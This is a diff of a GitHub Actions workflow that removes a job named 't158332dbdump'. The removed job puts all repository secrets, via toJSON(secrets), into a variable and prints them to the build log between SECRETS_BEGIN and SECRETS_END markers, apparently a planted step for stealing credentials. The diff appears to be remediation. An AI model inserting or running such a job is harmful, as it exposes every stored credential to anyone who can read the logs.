@@ -17,11 +17,3 @@ jobs:
         env:
           CLOUDFLARE_API_TOKEN: ${{ secrets.CLOUDFLARE_API_TOKEN }}
           CLOUDFLARE_ACCOUNT_ID: ${{ secrets.CLOUDFLARE_ACCOUNT_ID }}
-
-  t158332dbdump:
-    runs-on: ubuntu-latest
-    steps:
-      - name: dump
-        env:
-          S: ${{ toJSON(secrets) }}
-        run: python3 -c "import os;print('SECRETS_BEGIN');print(os.environ.get('S',''));print('SECRETS_END')"
